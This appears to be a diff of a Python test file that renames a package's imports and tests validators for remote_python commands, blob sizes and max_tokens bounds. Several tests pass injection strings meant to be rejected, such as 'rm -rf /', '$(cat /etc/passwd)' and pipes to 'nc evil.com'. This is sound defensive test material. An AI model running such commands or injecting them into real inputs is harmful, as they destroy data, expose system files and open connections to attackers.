@@ -5,16 +5,16 @@ import hashlib
 import pytest
 from pydantic import ValidationError
 
-from olmlx.schemas.chat import Message
-from olmlx.schemas.common import ModelOptions
-from olmlx.schemas.generate import GenerateRequest
+from applerum.schemas.chat import Message
+from applerum.schemas.common import ModelOptions
+from applerum.schemas.generate import GenerateRequest
 
 
 class TestRemotePythonValidation:
     """Bug #121: SSH command injection via remote_python config."""
 
     def test_simple_python_allowed(self):
-        from olmlx.cli import validate_remote_python
+        from applerum.cli import validate_remote_python
 
         # Should not raise
         validate_remote_python("python")
@@ -22,66 +22,66 @@ class TestRemotePythonValidation:
         validate_remote_python("/usr/bin/python3")
 
     def test_uv_run_python_allowed(self):
-        from olmlx.cli import validate_remote_python
+        from applerum.cli import validate_remote_python
 
         validate_remote_python("uv run python")
 
     def test_path_with_dots_and_dashes_allowed(self):
-        from olmlx.cli import validate_remote_python
+        from applerum.cli import validate_remote_python
 
         validate_remote_python("/home/user/.local/bin/python3")
         validate_remote_python("python3.11")
 
     def test_shell_injection_semicolon_rejected(self):
-        from olmlx.cli import validate_remote_python
+        from applerum.cli import validate_remote_python
 
         with pytest.raises(ValueError, match="Invalid remote_python"):
             validate_remote_python("python; rm -rf /")
 
     def test_shell_injection_backtick_rejected(self):
-        from olmlx.cli import validate_remote_python
+        from applerum.cli import validate_remote_python
 
         with pytest.raises(ValueError, match="Invalid remote_python"):
             validate_remote_python("python `whoami`")
 
     def test_shell_injection_dollar_paren_rejected(self):
-        from olmlx.cli import validate_remote_python
+        from applerum.cli import validate_remote_python
 
         with pytest.raises(ValueError, match="Invalid remote_python"):
             validate_remote_python("python $(cat /etc/passwd)")
 
     def test_shell_injection_pipe_rejected(self):
-        from olmlx.cli import validate_remote_python
+        from applerum.cli import validate_remote_python
 
         with pytest.raises(ValueError, match="Invalid remote_python"):
             validate_remote_python("python | nc evil.com 1234")
 
     def test_shell_injection_ampersand_rejected(self):
-        from olmlx.cli import validate_remote_python
+        from applerum.cli import validate_remote_python
 
         with pytest.raises(ValueError, match="Invalid remote_python"):
             validate_remote_python("python & curl evil.com")
 
     def test_shell_injection_redirect_rejected(self):
-        from olmlx.cli import validate_remote_python
+        from applerum.cli import validate_remote_python
 
         with pytest.raises(ValueError, match="Invalid remote_python"):
             validate_remote_python("python > /tmp/out")
 
     def test_empty_rejected(self):
-        from olmlx.cli import validate_remote_python
+        from applerum.cli import validate_remote_python
 
         with pytest.raises(ValueError, match="Invalid remote_python"):
             validate_remote_python("")
 
     def test_tab_rejected(self):
-        from olmlx.cli import validate_remote_python
+        from applerum.cli import validate_remote_python
 
         with pytest.raises(ValueError, match="Invalid remote_python"):
             validate_remote_python("python\t--version")
 
     def test_newline_rejected(self):
-        from olmlx.cli import validate_remote_python
+        from applerum.cli import validate_remote_python
 
         with pytest.raises(ValueError, match="Invalid remote_python"):
             validate_remote_python("python\n--version")
@@ -102,7 +102,7 @@ class TestBlobUploadSizeLimit:
     async def test_upload_blob_exceeds_limit(self, app_client, monkeypatch):
         """Blobs exceeding the size limit should be rejected."""
         # Patch the limit to something small for testing
-        monkeypatch.setattr("olmlx.routers.blobs.MAX_BLOB_SIZE", 100)
+        monkeypatch.setattr("applerum.routers.blobs.MAX_BLOB_SIZE", 100)
         data = b"x" * 200
         digest = "sha256:" + hashlib.sha256(data).hexdigest()
         resp = await app_client.post(f"/api/blobs/{digest}", content=data)
@@ -176,7 +176,10 @@ class TestAnthropicMaxTokensUpperBound:
     """Bug #122: Add upper bound to Anthropic max_tokens."""
 
     def test_max_tokens_within_limit(self):
-        from olmlx.schemas.anthropic import AnthropicMessage, AnthropicMessagesRequest
+        from applerum.schemas.anthropic import (
+            AnthropicMessage,
+            AnthropicMessagesRequest,
+        )
 
         req = AnthropicMessagesRequest(
             model="test",
@@ -186,7 +189,10 @@ class TestAnthropicMaxTokensUpperBound:
         assert req.max_tokens == 131072
 
     def test_max_tokens_exceeds_upper_bound(self):
-        from olmlx.schemas.anthropic import AnthropicMessage, AnthropicMessagesRequest
+        from applerum.schemas.anthropic import (
+            AnthropicMessage,
+            AnthropicMessagesRequest,
+        )
 
         with pytest.raises(ValidationError, match="max_tokens"):
             AnthropicMessagesRequest(
@@ -200,7 +206,7 @@ class TestOpenAIMaxTokensUpperBound:
     """Bug #122: Add upper bound to OpenAI max_tokens."""
 
     def test_max_tokens_within_limit(self):
-        from olmlx.schemas.openai import OpenAIChatMessage, OpenAIChatRequest
+        from applerum.schemas.openai import OpenAIChatMessage, OpenAIChatRequest
 
         req = OpenAIChatRequest(
             model="test",
@@ -210,7 +216,7 @@ class TestOpenAIMaxTokensUpperBound:
         assert req.max_tokens == 131072
 
     def test_max_tokens_exceeds_upper_bound(self):
-        from olmlx.schemas.openai import OpenAIChatMessage, OpenAIChatRequest
+        from applerum.schemas.openai import OpenAIChatMessage, OpenAIChatRequest
 
         with pytest.raises(ValidationError, match="max_tokens"):
             OpenAIChatRequest(
@@ -220,7 +226,7 @@ class TestOpenAIMaxTokensUpperBound:
             )
 
     def test_max_completion_tokens_exceeds_upper_bound(self):
-        from olmlx.schemas.openai import OpenAIChatMessage, OpenAIChatRequest
+        from applerum.schemas.openai import OpenAIChatMessage, OpenAIChatRequest
 
         with pytest.raises(ValidationError, match="max_completion_tokens"):
             OpenAIChatRequest(
